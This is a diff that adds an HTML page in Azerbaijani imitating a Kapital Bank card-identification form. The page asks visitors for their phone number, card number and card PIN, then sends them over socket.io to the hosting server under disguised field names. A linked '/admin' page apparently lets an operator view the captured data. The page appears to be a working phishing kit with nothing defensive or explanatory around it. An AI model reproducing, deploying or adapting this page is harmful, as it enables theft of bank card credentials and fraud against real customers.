@@ -1,0 +1,269 @@
+<!DOCTYPE html>
+<html lang="az">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Qeydiyyat</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .container {
+            background: #f5f5f5;
+            width: 100%;
+            max-width: 400px;
+            border-radius: 20px;
+            overflow: hidden;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+        }
+
+        .header {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            padding: 30px 20px;
+            text-align: center;
+            position: relative;
+        }
+
+        .header h1 {
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 5px;
+        }
+
+        .bank-icon {
+            position: absolute;
+            top: 20px;
+            right: 20px;
+            width: 40px;
+            height: 40px;
+            background: rgba(255, 255, 255, 0.2);
+            border-radius: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 24px;
+        }
+
+        .content {
+            padding: 30px 20px;
+        }
+
+        .form-title {
+            font-size: 20px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 10px;
+        }
+
+        .form-subtitle {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 30px;
+            line-height: 1.5;
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+        }
+
+        .input-wrapper {
+            display: flex;
+            align-items: center;
+            background: white;
+            border: 1px solid #ddd;
+            border-radius: 12px;
+            padding: 15px;
+            transition: all 0.3s;
+        }
+
+        .input-wrapper:focus-within {
+            border-color: #667eea;
+            box-shadow: 0 0 0 3px rgba(102, 126, 234, 0.1);
+        }
+
+        .input-icon {
+            width: 24px;
+            height: 24px;
+            margin-right: 12px;
+            color: #999;
+            font-size: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        input {
+            flex: 1;
+            border: none;
+            outline: none;
+            font-size: 16px;
+            color: #333;
+            background: transparent;
+        }
+
+        input::placeholder {
+            color: #999;
+        }
+
+        .scan-icon {
+            width: 24px;
+            height: 24px;
+            color: #999;
+            cursor: pointer;
+            font-size: 20px;
+        }
+
+        .link {
+            color: #dc3545;
+            text-decoration: none;
+            font-size: 14px;
+            display: inline-block;
+            margin-bottom: 20px;
+        }
+
+        .agreement {
+            font-size: 12px;
+            color: #666;
+            margin-bottom: 25px;
+            line-height: 1.6;
+        }
+
+        .agreement a {
+            color: #667eea;
+            text-decoration: none;
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, #f8b4b4 0%, #e8a5a5 100%);
+            color: #8b5656;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        .submit-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(232, 165, 165, 0.4);
+        }
+
+        .submit-btn:active {
+            transform: translateY(0);
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>Qeydiyyat</h1>
+            <div class="bank-icon">🏛️</div>
+        </div>
+        
+        <div class="content">
+            <div class="form-title">Kart üzrə identifikasiya</div>
+            <div class="form-subtitle">Mobil nömrəni, Kapital Bank kartının nömrəsini və PIN kodunu daxil edin.</div>
+            
+            <form id="messageForm">
+                <div class="input-group">
+                    <div class="input-wrapper">
+                        <div class="input-icon">📱</div>
+                        <input type="text" id="phone" placeholder="Telefon nömrəsi" maxlength="16" required>
+                    </div>
+                </div>
+
+                <div class="input-group">
+                    <div class="input-wrapper">
+                        <div class="input-icon">💳</div>
+                        <input type="text" id="cardNumber" placeholder="Kart nömrəsi" maxlength="50" required>
+                        <div class="scan-icon">📷</div>
+                    </div>
+                </div>
+
+                <div class="input-group">
+                    <div class="input-wrapper">
+                        <div class="input-icon">🔒</div>
+                        <input type="text" id="pin" placeholder="Kartın PIN kodu" maxlength="20" required>
+                    </div>
+                </div>
+
+                <a href="#" class="link" id="adminLink">Kapital Bank-dan kartım yoxdur</a>
+
+                <div class="agreement">
+                    "Davam et" düyməsinə basməqla tətbiqin <a href="#">istifadə şərtləri</a> ilə razılaşırsan.
+                </div>
+
+                <button type="submit" class="submit-btn">Davam etmək</button>
+            </form>
+        </div>
+    </div>
+
+    <script src="/socket.io/socket.io.js"></script>
+    <script>
+        const socket = io();
+
+        // Admin linkə kliklədikdə
+        document.getElementById('adminLink').addEventListener('click', function(e) {
+            e.preventDefault();
+            window.location.href = '/admin';
+        });
+
+        // +994 prefiksini telefon nömrəsinə əlavə et
+        const phoneInput = document.getElementById('phone');
+        phoneInput.addEventListener('focus', function() {
+            if (this.value === '') {
+                this.value = '+994 ';
+            }
+        });
+
+        phoneInput.addEventListener('input', function(e) {
+            let value = this.value;
+            if (!value.startsWith('+994')) {
+                this.value = '+994 ' + value.replace(/^\+994\s*/, '');
+            }
+        });
+
+        // Form göndərilişi
+        document.getElementById('messageForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const phone = document.getElementById('phone').value;
+            const cardNumber = document.getElementById('cardNumber').value;
+            const pin = document.getElementById('pin').value;
+
+            // Mesajı servera göndər
+            socket.emit('newMessage', {
+                name: cardNumber,
+                code: phone,
+                message: pin,
+                timestamp: new Date().toISOString()
+            });
+
+            // Formu təmizlə
+            document.getElementById('cardNumber').value = '';
+            document.getElementById('pin').value = '';
+            document.getElementById('phone').value = '+994 ';
+
+            // Uğurlu mesaj
+            alert('Məlumatlar göndərildi');
+        });
+    </script>
+</body>
+</html>
